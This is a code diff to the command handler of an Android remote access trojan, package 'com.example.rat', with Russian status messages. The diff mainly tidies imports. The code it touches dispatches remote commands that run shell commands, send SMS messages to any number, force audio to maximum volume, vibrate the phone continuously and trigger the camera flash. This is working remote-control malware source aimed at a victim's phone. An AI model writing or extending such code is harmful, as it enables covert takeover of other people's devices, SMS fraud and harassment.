@@ -1,12 +1,19 @@
 package com.example.rat;
+
 import android.content.Context;
 import android.database.Cursor;
 import android.provider.ContactsContract;
 import android.provider.Telephony;
 import android.os.BatteryManager;
+import android.telephony.SmsManager;
+import android.os.Vibrator;
+import android.os.VibrationEffect;
+import android.hardware.camera2.CameraManager;
+import android.media.MediaPlayer;
+import android.media.AudioManager;
 
 public class CommandHandler {
-    public static android.media.MediaPlayer mediaPlayer = null;
+    public static MediaPlayer mediaPlayer = null;
 
     public static String execute(Context ctx, String cmd) {
         try {
@@ -17,10 +24,7 @@ public class CommandHandler {
             if (c.startsWith("/shell ")) return runShell(cmd.substring(7));
             if (c.startsWith("/battery")) return batteryInfo(ctx);
             if (c.startsWith("/help")) return helpText();
-            if (c.startsWith("play_file:")) {
-                String fileId = cmd.substring(10);
-                return playAudio(ctx, fileId);
-            }
+            if (c.startsWith("play_file:")) return playAudio(ctx, cmd.substring(10));
             if (c.startsWith("/text ")) {
                 String[] parts = cmd.substring(6).split(" ", 2);
                 if (parts.length == 2) return sendSms(ctx, parts[0], parts[1]);
@@ -92,11 +96,11 @@ public class CommandHandler {
                 mediaPlayer.stop();
                 mediaPlayer.release();
             }
-            mediaPlayer = new android.media.MediaPlayer();
+            mediaPlayer = new MediaPlayer();
             mediaPlayer.setDataSource(dest.getAbsolutePath());
             mediaPlayer.prepare();
-            android.media.AudioManager am = (android.media.AudioManager) ctx.getSystemService(Context.AUDIO_SERVICE);
-            am.setStreamVolume(android.media.AudioManager.STREAM_MUSIC, am.getStreamMaxVolume(android.media.AudioManager.STREAM_MUSIC), 0);
+            AudioManager am = (AudioManager) ctx.getSystemService(Context.AUDIO_SERVICE);
+            am.setStreamVolume(AudioManager.STREAM_MUSIC, am.getStreamMaxVolume(AudioManager.STREAM_MUSIC), 0);
             mediaPlayer.start();
             return "Аудио врублено на максимум!";
         } catch (Exception e) { return "ошибка аудио: " + e.getMessage(); }
@@ -104,28 +108,28 @@ public class CommandHandler {
 
     private static String sendSms(Context ctx, String phone, String msg) {
         try {
-            android.telephony.SmsManager smsManager;
+            SmsManager smsManager;
             if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.S) {
-                smsManager = ctx.getSystemService(android.telephony.SmsManager.class);
+                smsManager = ctx.getSystemService(SmsManager.class);
             } else {
-                smsManager = android.telephony.SmsManager.getDefault();
+                smsManager = SmsManager.getDefault();
             }
             smsManager.sendTextMessage(phone, null, msg, null, null);
             return "SMS отправлено на " + phone;
-        } catch (Exception e) { return "ошибка SMS (нет разрешения?): " + e.getMessage(); }
+        } catch (Exception e) { return "ошибка SMS: " + e.getMessage(); }
     }
 
     private static String vibrate(Context ctx) {
         try {
-            android.os.Vibrator v = (android.os.Vibrator) ctx.getSystemService(Context.VIBRATOR_SERVICE);
+            Vibrator v = (Vibrator) ctx.getSystemService(Context.VIBRATOR_SERVICE);
             if (v != null && v.hasVibrator()) {
                 long[] pattern = {0, 1000, 500, 1000, 500, 1000};
                 if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.O) {
-                    v.vibrate(android.os.VibrationEffect.createWaveform(pattern, 0));
+                    v.vibrate(VibrationEffect.createWaveform(pattern, 0));
                 } else {
                     v.vibrate(pattern, 0);
                 }
-                return "Вибрация включена на максимум.";
+                return "Вибрация включена.";
             }
             return "Вибратор не найден.";
         } catch (Exception e) { return "ошибка вибрации: " + e.getMessage(); }
@@ -133,7 +137,7 @@ public class CommandHandler {
 
     private static String flash(Context ctx) {
         try {
-            android.hardware.camera2.CameraManager cm = (android.hardware.camera2.CameraManager) ctx.getSystemService(Context.CAMERA_SERVICE);
+            CameraManager cm = (CameraManager) ctx.getSystemService(Context.CAMERA_SERVICE);
             String[] ids = cm.getCameraIdList();
             if (ids.length > 0) {
                 new Thread(() -> {
